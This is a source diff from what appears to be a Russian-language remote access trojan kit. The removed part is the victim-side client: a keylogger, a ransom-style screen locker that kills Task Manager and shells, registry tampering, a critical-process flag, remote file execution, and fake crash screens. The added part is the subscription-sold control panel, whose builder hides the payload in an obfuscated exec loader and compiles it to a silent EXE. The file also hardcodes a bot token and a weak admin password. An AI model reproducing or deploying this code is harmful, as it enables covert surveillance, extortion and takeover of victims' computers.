@@ -1,565 +1,496 @@
-import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile
-import platform, getpass, shutil, re, random, io, queue
-from concurrent.futures import ThreadPoolExecutor
+import json, base64, secrets, time, asyncio, contextlib, bcrypt, os, zlib, requests, subprocess, tempfile, shutil, sys, zipfile
+from datetime import datetime, timedelta, timezone
+from contextlib import asynccontextmanager
+from fastapi import FastAPI, WebSocket, WebSocketDisconnect, Request, Response, Form, UploadFile, File
+from fastapi.responses import HTMLResponse, JSONResponse, FileResponse, StreamingResponse
+import uvicorn
+import firebase_admin
+from firebase_admin import credentials, firestore
+from google.cloud.firestore_v1.base_query import FieldFilter
+from starlette.websockets import WebSocketState
+from pydantic import BaseModel
 
-try: import winreg
-except ImportError: winreg = None
-try: import websockets
-except ImportError: sys.exit(1)
-try: import cv2
-except ImportError: cv2 = None
-try: import numpy as np
-except ImportError: np = None
-try: import sounddevice as sd
-except ImportError: sd = None
-try: import psutil
-except ImportError: psutil = None
-try: import tkinter as tk
-except ImportError: HAVE_TK = False
-else: HAVE_TK = True
-try: import sqlite3
-except ImportError: sqlite3 = None
-try: import win32crypt
-except ImportError: win32crypt = None
-try: import keyboard
-except ImportError: keyboard = None
-try: import pygame
-except ImportError: pygame = None
-try: import winsound
-except ImportError: winsound = None
+clients = {}
+admin_connections = {}
+active_users = set()
+
+TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
+TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
+ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
+ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
+CONTACT = "@WebKaraTeam"
+PORT = int(os.environ.get("PORT", "10000"))
+
 try:
-    from PIL import Image, ImageTk
-    HAVE_PIL = True
-except ImportError:
-    HAVE_PIL = False
+    cred_path = "/etc/secrets/firebase-key.json"
+    if os.path.exists(cred_path):
+        cred = credentials.Certificate(cred_path)
+        firebase_admin.initialize_app(cred)
+        db = firestore.client()
+    else:
+        local_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "firebase-key.json")
+        if os.path.exists(local_path):
+            cred = credentials.Certificate(local_path)
+            firebase_admin.initialize_app(cred)
+            db = firestore.client()
+        else:
+            raise Exception("Firebase key not found")
+except Exception as e:
+    print(f"CRITICAL ERROR: Firebase init failed - {e}")
+    raise SystemExit(1)
 
-CFG_B64 = "CFG_B64"
-CFG_KEY = "CFG_KEY"
-
-def get_config():
+def _w(coll, field, op, value): return coll.where(filter=FieldFilter(field, op, value))
+def _now() -> datetime: return datetime.now(timezone.utc)
+def _parse_iso(s):
+    if not s: return None
     try:
-        decoded = base64.b64decode(CFG_B64.encode()).decode()
-        result = "".join(chr(ord(ch) ^ ord(CFG_KEY[i % len(CFG_KEY)])) for i, ch in enumerate(decoded))
-        return json.loads(result)
+        dt = datetime.fromisoformat(str(s).replace("Z", "+00:00"))
+        if dt.tzinfo is None: dt = dt.replace(tzinfo=timezone.utc)
+        return dt
     except: return None
 
-cfg = get_config()
-if not cfg: sys.exit(1)
+class LoginData(BaseModel): username: str; password: str
+class RegisterData(BaseModel): username: str; password: str
+class ActivateData(BaseModel): key: str; password: str
+class AdminActionData(BaseModel): username: str; action: str; amount: int = 0
 
-SERVER_WS = cfg.get("server", "").strip().rstrip("/")
-CLIENT_TOKEN = cfg.get("token", "")
-CLIENT_ID = cfg.get("client_id", socket.gethostname().replace(" ", "_").lower())
+async def _to_thread(fn, *args, **kwargs): return await asyncio.to_thread(fn, *args, **kwargs)
+def _hash_password(plain: str) -> str: return bcrypt.hashpw(plain.encode(), bcrypt.gensalt()).decode()
+def _check_password(plain: str, stored: str) -> bool:
+    if stored.startswith("$2"):
+        try: return bcrypt.checkpw(plain.encode(), stored.encode())
+        except: return False
+    return secrets.compare_digest(plain, stored)
 
-ws_conn = None
-ws_loop = None
-ws_lock = threading.Lock()
-_send_queue = queue.Queue(maxsize=300)
+def _create_session_sync(username: str, role: str) -> str:
+    token = secrets.token_urlsafe(32)
+    db.collection("sessions").document(token).set({"username": username, "role": role, "expires_at": (_now() + timedelta(days=7)).isoformat()})
+    return token
 
-_stream_stop_event = threading.Event()
-_mic_stop_event = threading.Event()
-_cam_stop_event = threading.Event()
+async def create_session(username: str, role: str) -> str: return await _to_thread(_create_session_sync, username, role)
 
-_kl_running = False
-_kl_hook = None
-_kl_buffer = collections.deque(maxlen=5000)
+def _validate_session_sync(token: str):
+    if not token: return None
+    doc = db.collection("sessions").document(token).get()
+    if not doc.exists: return None
+    d = doc.to_dict()
+    if _now() > _parse_iso(d.get("expires_at")): return None
+    return d
 
-def _ensure_sender():
-    if not hasattr(_ensure_sender, "thread") or not _ensure_sender.thread.is_alive():
-        t = threading.Thread(target=_sender_loop, daemon=True)
-        t.start()
-        _ensure_sender.thread = t
+async def validate_session(token: str): return await _to_thread(_validate_session_sync, token)
 
-def _sender_loop():
-    while True:
-        try: kind, payload = _send_queue.get(timeout=1.0)
-        except queue.Empty: continue
-        with ws_lock:
-            conn, loop = ws_conn, ws_loop
-        if not conn or not loop or not loop.is_running(): continue
-        try: asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
-        except: pass
-
-def send_ws_json(payload):
-    _ensure_sender()
-    try: data = json.dumps(payload, ensure_ascii=False)
-    except: return
-    try: _send_queue.put_nowait(("txt", data))
-    except queue.Full:
-        for _ in range(50):
-            try: _send_queue.get_nowait()
-            except: break
-        try: _send_queue.put_nowait(("txt", data))
-        except: pass
-
-def send_ws_bin_direct(payload):
-    with ws_lock:
-        conn, loop = ws_conn, ws_loop
-    if not conn or not loop or not loop.is_running(): return False
+def read_html_file(filename):
     try:
-        asyncio.run_coroutine_threadsafe(conn.send(payload), loop)
+        with open(os.path.join(os.path.dirname(os.path.abspath(__file__)), filename), "r", encoding="utf-8") as f: return f.read()
+    except: return "<h1>Error: file not found</h1>"
+
+HTML_LOGIN = """<!DOCTYPE html><html><head><meta charset="UTF-8"><title>KARA | Login</title><style>body{background:#050505;color:#fff;font-family:'JetBrains Mono',monospace;display:flex;justify-content:center;align-items:center;height:100vh;margin:0;}.box{background:#0a0a0a;padding:40px;border-radius:8px;border:1px solid #4a0e4a;width:320px;text-align:center;}input{width:90%;padding:12px;margin:10px 0;background:#000;border:1px solid #4a0e4a;color:#fff;border-radius:4px;font-family:inherit;}button{width:100%;padding:12px;background:#ff00ff;color:#000;border:none;border-radius:4px;cursor:pointer;font-weight:bold;font-family:inherit;margin-top:10px;}button:hover{background:#d000d0;}.error{color:#ff3333;font-size:0.9em;margin-top:10px;}a{color:#ff00ff;text-decoration:none;font-size:0.8em;display:block;margin-top:15px;}</style></head><body><div class="box"><h2 style="color:#ff00ff;margin-bottom:20px;">KARA LOGIN</h2><form id="loginForm"><input type="text" id="username" placeholder="Login" required autocomplete="off"><input type="password" id="password" placeholder="Password" required><button type="submit">ENTER SYSTEM</button></form><div id="err" class="error"></div><a href="/register">Register</a></div><script>document.getElementById('loginForm').onsubmit=async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const r=await fetch('/login',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})});const d=await r.json();if(d.ok)window.location.href='/';else document.getElementById('err').innerText=d.error||'Error';};</script></body></html>"""
+HTML_REGISTER = """<!DOCTYPE html><html><head><meta charset="UTF-8"><title>KARA | Register</title><style>body{background:#050505;color:#fff;font-family:'JetBrains Mono',monospace;display:flex;justify-content:center;align-items:center;height:100vh;margin:0;}.box{background:#0a0a0a;padding:40px;border-radius:8px;border:1px solid #4a0e4a;width:320px;text-align:center;}input{width:90%;padding:12px;margin:10px 0;background:#000;border:1px solid #4a0e4a;color:#fff;border-radius:4px;font-family:inherit;}button{width:100%;padding:12px;background:#ff00ff;color:#000;border:none;border-radius:4px;cursor:pointer;font-weight:bold;font-family:inherit;margin-top:10px;}button:hover{background:#d000d0;}.error{color:#ff3333;font-size:0.9em;margin-top:10px;}a{color:#ff00ff;text-decoration:none;font-size:0.8em;display:block;margin-top:15px;}</style></head><body><div class="box"><h2 style="color:#ff00ff;margin-bottom:20px;">KARA REGISTER</h2><form id="regForm"><input type="text" id="username" placeholder="Login" required autocomplete="off"><input type="password" id="password" placeholder="Password" required><button type="submit">CREATE ACCOUNT</button></form><div id="err" class="error"></div><a href="/login">Login</a></div><script>document.getElementById('regForm').onsubmit=async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const r=await fetch('/register',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})});const d=await r.json();if(d.ok)window.location.href='/';else document.getElementById('err').innerText=d.error||'Error';};</script></body></html>"""
+
+@asynccontextmanager
+async def lifespan(app: FastAPI):
+    asyncio.create_task(_notify_worker())
+    yield
+
+app = FastAPI(lifespan=lifespan)
+
+def _cookie_kwargs(request: Request):
+    secure = request.url.scheme == "https" or request.headers.get("x-forwarded-proto") == "https"
+    return dict(max_age=604800, httponly=True, samesite="lax", secure=secure)
+
+@app.get("/")
+async def get_root(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return HTMLResponse(HTML_LOGIN)
+    return HTMLResponse(read_html_file("index.html"))
+
+@app.get("/login")
+async def get_login(): return HTMLResponse(HTML_LOGIN)
+@app.get("/register")
+async def get_register(): return HTMLResponse(HTML_REGISTER)
+
+@app.post("/register")
+async def register(data: RegisterData):
+    if list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream()): return JSONResponse({"error": "Username taken"}, status_code=400)
+    db.collection("users").add({"username": data.username, "password": _hash_password(data.password), "role": "user", "expires_at": None, "banned": False})
+    return {"ok": True}
+
+@app.post("/activate")
+async def activate(request: Request, data: ActivateData):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not logged in"}, status_code=401)
+    docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+    if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
+    u = docs[0]
+    if not _check_password(data.password, u.to_dict().get("password", "")): return JSONResponse({"error": "Wrong password"}, status_code=401)
+    keys = list(_w(db.collection("keys"), "key", "==", data.key).limit(1).stream())
+    if not keys: return JSONResponse({"error": "Invalid key"}, status_code=400)
+    k_doc = keys[0]; k_d = k_doc.to_dict()
+    if k_d.get("used_by") is not None: return JSONResponse({"error": "Key already used"}, status_code=400)
+    exp = (_now() + timedelta(days=k_d.get("days", 30))).isoformat()
+    def _do():
+        u.reference.update({"expires_at": exp}); k_doc.reference.update({"used_by": session["username"]})
+    await _to_thread(_do)
+    return {"ok": True}
+
+@app.post("/login")
+async def login(request: Request, data: LoginData):
+    docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream()))
+    if not docs: return JSONResponse({"error": "Wrong login or password"}, status_code=401)
+    u = docs[0]; ud = u.to_dict()
+    if ud.get("banned"): return JSONResponse({"error": "You are banned"}, status_code=403)
+    if not _check_password(data.password, ud.get("password", "")): return JSONResponse({"error": "Wrong login or password"}, status_code=401)
+    token = await create_session(data.username, ud.get("role", "user"))
+    resp = JSONResponse({"ok": True}); resp.set_cookie(key="session_token", value=token, **_cookie_kwargs(request)); return resp
+
+@app.get("/logout")
+async def logout(request: Request):
+    token = request.cookies.get("session_token")
+    if token: await _to_thread(lambda: db.collection("sessions").document(token).delete())
+    resp = JSONResponse({"ok": True}); resp.delete_cookie("session_token", path="/"); return resp
+
+@app.get("/me")
+async def me(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return {"role": "guest"}
+    def _do():
+        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+        if docs:
+            u = docs[0].to_dict()
+            if u.get("banned"): return {"role": "guest"}
+            return {"role": u.get("role"), "username": session["username"], "expires_at": u.get("expires_at")}
+        return {"role": "guest"}
+    return await _to_thread(_do)
+
+@app.get("/get_users")
+async def get_users(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    def _do():
+        users = []
+        for doc in db.collection("users").stream():
+            d = doc.to_dict()
+            users.append({"username": d.get("username"), "role": d.get("role", "user"), "expires_at": d.get("expires_at"), "banned": d.get("banned", False)})
+        return users
+    return {"users": await _to_thread(_do)}
+
+@app.post("/admin_action")
+async def admin_action(request: Request, data: AdminActionData):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    if data.username == ADMIN_LOGIN and data.action in ["ban", "remove_admin", "remove_days"]: return JSONResponse({"error": "Cannot modify main admin"}, status_code=400)
+
+    def _do():
+        docs = list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream())
+        if not docs: return False
+        u = docs[0]; ud = u.to_dict()
+        if data.action == "ban": u.reference.update({"banned": True})
+        elif data.action == "unban": u.reference.update({"banned": False})
+        elif data.action == "make_admin": u.reference.update({"role": "admin"})
+        elif data.action == "remove_admin": u.reference.update({"role": "user"})
+        elif data.action == "add_days":
+            exp = _parse_iso(ud.get("expires_at")) or _now()
+            u.reference.update({"expires_at": (exp + timedelta(days=data.amount)).isoformat()})
+        elif data.action == "remove_days":
+            exp = _parse_iso(ud.get("expires_at"))
+            if exp: u.reference.update({"expires_at": (exp - timedelta(days=data.amount)).isoformat()})
         return True
-    except: return False
+    ok = await _to_thread(_do)
+    return {"ok": True} if ok else {"error": "User not found"}
 
-def effect_shake(duration=5):
-    if sys.platform != "win32": return
-    def _shake():
+@app.post("/generate_key")
+async def gen_key(days: int, request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session["role"] != "admin": return {"error": "access denied"}
+    import random, string
+    key = f"KARA-{''.join(random.choices(string.ascii_uppercase + string.digits, k=6))}"
+    await _to_thread(lambda: db.collection("keys").add({"key": key, "days": days, "used_by": None}))
+    return {"key": key}
+
+@app.get("/get_keys")
+async def get_keys(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session["role"] != "admin": return {"keys": []}
+    def _do(): return [{"key": d.to_dict().get("key"), "days": d.to_dict().get("days")} for d in db.collection("keys").stream() if d.to_dict().get("used_by") is None]
+    return {"keys": await _to_thread(_do)}
+
+@app.post("/upload_chunk")
+async def upload_chunk(request: Request, client_id: str = Form(...), file_id: str = Form(...), chunk_index: int = Form(...), total_chunks: int = Form(...), filename: str = Form(...), path: str = Form("%TEMP%"), chunk: UploadFile = File(...)):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or client_id not in clients: return {"error": "client offline"}
+    chunk_data = await chunk.read()
+    header = {"file": {"file_id": file_id, "filename": filename, "chunk_index": chunk_index, "total_chunks": total_chunks, "path": path, "size": len(chunk_data)}}
+    try:
+        if clients[client_id]["ws"].client_state != WebSocketState.CONNECTED: return {"error": "client ws disconnected"}
+        await clients[client_id]["ws"].send_text(json.dumps(header))
+        await clients[client_id]["ws"].send_bytes(chunk_data)
+        return {"status": "ok"}
+    except Exception as e: return {"error": str(e)}
+
+@app.post("/build_exe")
+async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False), build_type: str = Form("py")):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
+
+    docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream()))
+    if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
+    u = docs[0].to_dict()
+    if u.get("role") != "admin":
+        exp = _parse_iso(u.get("expires_at"))
+        if not exp or _now() > exp:
+            return JSONResponse({"error": "Подписка истекла или отсутствует"}, status_code=403)
+
+    owner = session["username"]
+    safe_name = "".join(c for c in name if c.isalnum() or c in "._-") or "client"
+
+    base_url = os.environ.get("PUBLIC_BASE", "").strip().rstrip("/")
+    if not base_url: return JSONResponse({"error": "PUBLIC_BASE not configured"}, status_code=500)
+    if base_url.startswith("https://"): base_url = "wss://" + base_url[len("https://"):]
+    elif base_url.startswith("http://"): base_url = "ws://" + base_url[len("http://"):]
+    if not base_url.endswith("/ws/client"): base_url = f"{base_url}/ws/client"
+
+    dir_path = os.path.dirname(os.path.abspath(__file__))
+    try:
+        with open(os.path.join(dir_path, "client2.py"), "r", encoding="utf-8") as f: payload_code = f.read()
+    except FileNotFoundError: return JSONResponse({"error": "client2.py not found"}, status_code=500)
+
+    token = secrets.token_urlsafe(24)
+    client_id = f"{safe_name}_{secrets.token_hex(3)}"
+
+    config = {"owner": owner, "server": base_url, "token": token, "client_id": client_id, "mutex": mutex, "antivps": antivps}
+    key = "Nikt0Key"
+    encrypted = "".join(chr(ord(ch) ^ ord(key[i % len(key)])) for i, ch in enumerate(json.dumps(config)))
+    enc_b64 = base64.b64encode(encrypted.encode()).decode()
+
+    final_payload = payload_code.replace('CFG_B64 = "CFG_B64"', f'CFG_B64 = "{enc_b64}"').replace('CFG_KEY = "CFG_KEY"', f'CFG_KEY = "{key}"')
+
+    def _reg():
+        db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id})
+    await _to_thread(_reg)
+
+    if build_type == "py" or stub == "python":
+        compressed = zlib.compress(final_payload.encode())
+        xor_key = secrets.token_bytes(16)
+        key_b64 = base64.b64encode(xor_key).decode()
+        xor_data = bytes([b ^ xor_key[i % len(xor_key)] for i, b in enumerate(compressed)])
+        enc_payload = base64.b64encode(xor_data).decode()
+
+        loader = f"""import zlib, base64
+key = base64.b64decode("{key_b64}")
+data = base64.b64decode("{enc_payload}")
+raw = bytes([b ^ key[i % len(key)] for i, b in enumerate(data)])
+exec(zlib.decompress(raw).decode())
+"""
+        return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
+
+    elif build_type == "exe":
         try:
-            hwnds = []
-            EnumProc = ctypes.WINFUNCTYPE(ctypes.c_bool, ctypes.c_void_p, ctypes.c_void_p)
-            def cb(hwnd, _):
-                if ctypes.windll.user32.IsWindowVisible(hwnd): hwnds.append(hwnd)
-                return True
-            ctypes.windll.user32.EnumWindows(EnumProc(cb), 0)
-            end = time.time() + int(duration)
-            while time.time() < end:
-                for hwnd in hwnds[:30]:
-                    rect = ctypes.wintypes.RECT()
-                    ctypes.windll.user32.GetWindowRect(hwnd, ctypes.byref(rect))
-                    ctypes.windll.user32.MoveWindow(hwnd, rect.left + random.randint(-15, 15), rect.top + random.randint(-15, 15), rect.right - rect.left, rect.bottom - rect.top, True)
-                time.sleep(0.1)
-        except: pass
-    threading.Thread(target=_shake, daemon=True).start()
-
-def effect_invert(duration=5):
-    if sys.platform != "win32": return
-    def _invert():
-        try:
-            hdc = ctypes.windll.user32.GetDC(0)
-            ctypes.windll.gdi32.SetROP2(hdc, 6)
-            sw = ctypes.windll.user32.GetSystemMetrics(0)
-            sh = ctypes.windll.user32.GetSystemMetrics(1)
-            ctypes.windll.gdi32.Rectangle(hdc, 0, 0, sw, sh)
-            time.sleep(int(duration))
-            ctypes.windll.user32.ReleaseDC(0, hdc)
-        except: pass
-    threading.Thread(target=_invert, daemon=True).start()
-
-def effect_monitor_off(duration=5):
-    if sys.platform != "win32": return
-    def _off():
-        try:
-            ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2)
-            time.sleep(int(duration))
-            ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1)
-        except: pass
-    threading.Thread(target=_off, daemon=True).start()
-
-def effect_bsod(duration=5):
-    if not HAVE_TK: return
-    def _show():
-        try:
-            root = tk.Tk()
-            root.attributes("-fullscreen", True)
-            root.attributes("-topmost", True)
-            root.configure(bg="#0078D7")
-            tk.Label(root, text=":(", font=("Segoe UI", 100, "bold"), fg="white", bg="#0078D7").pack(pady=(60, 20))
-            tk.Label(root, text="Твой ПК столкнулся с проблемой и будет перезагружен.", font=("Segoe UI", 22), fg="white", bg="#0078D7", wraplength=800).pack(pady=10)
-            tk.Label(root, text="Сбор данных об ошибке... 0% завершено", font=("Segoe UI", 14), fg="white", bg="#0078D7").pack(pady=20)
-            root.after(int(duration) * 1000, root.destroy)
-            root.mainloop()
-        except: pass
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_screamer():
-    if not HAVE_TK: return
-    def _show():
-        try:
-            root = tk.Tk()
-            root.attributes("-fullscreen", True)
-            root.attributes("-topmost", True)
-            root.configure(bg="black")
-            if winsound:
-                try: winsound.Beep(2500, 800)
-                except: pass
-            tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
-            root.after(3000, root.destroy)
-            root.mainloop()
-        except: pass
-    threading.Thread(target=_show, daemon=True).start()
-
-def run_locker(password, text, tg_contact):
-    global _locker_window
-    if not HAVE_TK: return
-    if _locker_window and _locker_window.winfo_exists():
-        _locker_window.deiconify()
-        return
-
-    unlocked = threading.Event()
-    _locker_window = tk.Tk()
-    _locker_window.title("LOCKER")
-    _locker_window.configure(bg="#000000")
-    _locker_window.attributes("-fullscreen", True)
-    _locker_window.attributes("-topmost", True)
-
-    def block_close(event=None):
-        if not unlocked.is_set():
-            _locker_window.attributes("-fullscreen", True)
-            _locker_window.attributes("-topmost", True)
-            return "break"
-
-    _locker_window.protocol("WM_DELETE_WINDOW", block_close)
-    _locker_window.bind("<Alt-F4>", block_close)
-
-    frame = tk.Frame(_locker_window, bg="#000000")
-    frame.place(relx=0.5, rely=0.5, anchor="center")
-
-    tk.Label(frame, text="!!! ВНИМАНИЕ !!!", font=("Impact", 40, "bold"), fg="red", bg="#000000").pack(pady=(0, 20))
-    tk.Label(frame, text=text, font=("Consolas", 14, "bold"), fg="#ff3333", bg="#000000", justify="left", wraplength=900).pack(pady=(0, 20))
-
-    entry = tk.Entry(frame, font=("Consolas", 18, "bold"), width=30, justify="center", bg="#0a0a0a", fg="#ff0000", insertbackground="#ff0000", relief="flat", bd=10)
-    entry.pack(pady=(0, 20))
-    entry.focus_force()
-
-    tk.Label(frame, text=f"Контакт: {tg_contact}", fg="#777777", bg="#000000", font=("Consolas", 14, "bold")).pack(pady=10)
-
-    def check(_=None):
-        if entry.get().strip() == password:
-            unlocked.set()
-            _finish()
-        else:
-            entry.delete(0, tk.END)
-
-    entry.bind("<Return>", check)
-    _locker_window.bind("<Return>", check)
-
-    def _finish():
-        try:
-            if winsound: winsound.PlaySound(None, winsound.SND_PURGE)
-            if pygame and pygame.mixer.get_init(): pygame.mixer.music.stop(); pygame.mixer.quit()
-        except: pass
-        try: _locker_window.destroy()
-        except: pass
-        globals()["_locker_window"] = None
-
-    def _taskkiller():
-        while not unlocked.is_set():
             try:
-                if psutil:
-                    for p in psutil.process_iter(["name"]):
-                        if (p.info.get("name") or "").lower() in ("taskmgr.exe","cmd.exe","powershell.exe","regedit.exe","processhacker.exe"):
-                            try: p.kill()
-                            except: pass
-            except: pass
-            time.sleep(1.0)
+                subprocess.run([sys.executable, "-m", "PyInstaller", "--version"], check=True, capture_output=True)
+            except:
+                subprocess.run([sys.executable, "-m", "pip", "install", "pyinstaller"], check=True, capture_output=True)
 
-    threading.Thread(target=_taskkiller, daemon=True).start()
-    _locker_window.mainloop()
+            temp_dir = tempfile.mkdtemp()
+            script_path = os.path.join(temp_dir, "client.py")
 
-def unlock_locker():
-    global _locker_window
-    if _locker_window and _locker_window.winfo_exists():
-        try: _locker_window.destroy()
-        except: pass
-        _locker_window = None
+            with open(script_path, "w", encoding="utf-8") as f:
+                f.write(final_payload)
 
-def make_critical():
-    if sys.platform != "win32": return
-    try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
-        send_ws_json({"type": "log", "text": "[PROTECT] процесс помечен критическим."})
-    except: pass
+            cmd = [
+                sys.executable, "-m", "PyInstaller",
+                "--noconfirm", "--onefile", "--noconsole",
+                "--collect-all", "cv2",
+                "--collect-all", "numpy",
+                "--collect-all", "mss",
+                "--collect-all", "websockets",
+                "--collect-all", "sounddevice",
+                "--hidden-import", "tkinter",
+                "--name", safe_name,
+                script_path
+            ]
+            subprocess.run(cmd, cwd=temp_dir, check=True, capture_output=True)
 
-def disable_taskmgr():
-    if not winreg: return
-    try:
-        k = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
-        winreg.CloseKey(k)
-        send_ws_json({"type": "log", "text": "[PROTECT] диспетчер отключён."})
-    except: pass
+            exe_path = os.path.join(temp_dir, "dist", f"{safe_name}.exe")
+            if not os.path.exists(exe_path):
+                return JSONResponse({"error": "EXE not built"}, status_code=500)
 
-def enable_taskmgr():
-    if not winreg: return
-    try:
-        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 0)
-        winreg.CloseKey(k)
-        send_ws_json({"type": "log", "text": "[PROTECT] диспетчер разблокирован."})
-    except: pass
+            return FileResponse(exe_path, media_type="application/octet-stream", headers={"Content-Disposition": f"attachment; filename={safe_name}.exe"})
 
-def kill_rat():
-    try:
-        if winreg:
-            k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
-            winreg.DeleteValue(k, "WindowsUpdateSvc")
-            winreg.CloseKey(k)
-    except: pass
-    os._exit(0)
+        except Exception as e:
+            return JSONResponse({"error": f"Build failed: {str(e)}"}, status_code=500)
 
-def sys_info(cmd):
-    if not psutil:
-        send_ws_json({"type": "log", "text": "pip install psutil"})
-        return
-    try:
-        if cmd == "sys_system":
-            send_ws_json({"type": "log", "text": f"OS: {platform.system()} {platform.release()}\nCPU: {platform.processor()}\nRAM: {round(psutil.virtual_memory().total / (1024**3), 2)} GB"})
-        elif cmd == "sys_cpu":
-            send_ws_json({"type": "log", "text": f"CPU: {psutil.cpu_percent()}%\nRAM: {psutil.virtual_memory().percent}%"})
-        elif cmd == "sys_disks":
-            info = "\n".join(f"{p.device} {p.fstype} {round(p.usage.total / (1024**3), 2)}GB" for p in psutil.disk_partitions() if p.fstype)
-            send_ws_json({"type": "log", "text": info or "нет дисков"})
-        elif cmd == "sys_procs":
-            procs = []
-            for p in psutil.process_iter(["pid", "name"]):
-                try: procs.append({"pid": p.info["pid"], "name": p.info["name"]})
-                except: pass
-            send_ws_json({"type": "proc_list", "procs": procs})
-    except Exception as e:
-        send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
+    return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
-def kill_proc(pid):
-    try:
-        if psutil:
-            psutil.Process(int(pid)).kill()
-            send_ws_json({"type": "log", "text": f"[TASKMGR] убит {pid}"})
-    except Exception as e:
-        send_ws_json({"type": "log", "text": f"[TASKMGR] ошибка: {e}"})
+_notify_lock = asyncio.Lock()
+_notify_pending = False
 
-def run_file_b64(filename, b64data):
-    try:
-        path = os.path.join(tempfile.gettempdir(), filename)
-        with open(path, "wb") as f: f.write(base64.b64decode(b64data))
-        os.startfile(path)
-        send_ws_json({"type": "log", "text": f"[FILE] запущен: {filename}"})
-    except Exception as e:
-        send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
-
-def start_keylogger():
-    global _kl_running, _kl_hook
-    if keyboard is None:
-        send_ws_json({"type": "log", "text": "[KL] pip install keyboard"})
-        return
-    if _kl_running: return
-    _kl_running = True
-
-    def _on_key(event):
-        if not _kl_running: return
-        try:
-            _kl_buffer.append(event.name)
-            if event.name in ("space", "enter", "tab"): _kl_buffer.append(" ")
-        except: pass
-
-    try:
-        _kl_hook = keyboard.on_press(_on_key, suppress=False)
-        send_ws_json({"type": "log", "text": "[KL] запущен."})
-    except Exception as e:
-        _kl_running = False
-        send_ws_json({"type": "log", "text": f"[KL] ошибка: {e}"})
-
-def stop_keylogger():
-    global _kl_running, _kl_hook
-    if not _kl_running: return
-    _kl_running = False
-    if _kl_hook and keyboard:
-        try: keyboard.unhook(_kl_hook)
-        except:
-            try: keyboard.unhook_all()
-            except: pass
-    _kl_hook = None
-    _kl_buffer.clear()
-    send_ws_json({"type": "log", "text": "[KL] остановлен, буфер очищен."})
-
-def kl_flush_worker():
-    global _kl_buffer
+async def _notify_worker():
+    global _notify_pending
     while True:
-        time.sleep(1.0)
-        if not _kl_running: continue
-        if _kl_buffer:
-            try:
-                text = "".join(_kl_buffer)
-                _kl_buffer.clear()
-                send_ws_json({"type": "log", "text": f"[KL] {text}"})
+        await asyncio.sleep(0.15)
+        async with _notify_lock:
+            if not _notify_pending: continue
+            _notify_pending = False
+        await _do_notify()
+
+async def _do_notify():
+    if not admin_connections: return
+    snapshot = list(clients.items())
+    for ws, sess in list(admin_connections.items()):
+        try:
+            clist = []
+            for cid, c in snapshot:
+                if sess.get("role") == "admin" or c.get("owner") == sess.get("username"):
+                    clist.append({
+                        "id": cid,
+                        "name": c.get("name", cid),
+                        "owner": c.get("owner", "Unknown"),
+                        "status": "online"
+                    })
+            await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
+        except Exception as e:
+            pass
+
+async def notify_clients():
+    global _notify_pending
+    async with _notify_lock: _notify_pending = True
+
+async def _broadcast_admin(payload: str, owner: str):
+    for ws, sess in list(admin_connections.items()):
+        if sess.get("role") == "admin" or sess.get("username") == owner:
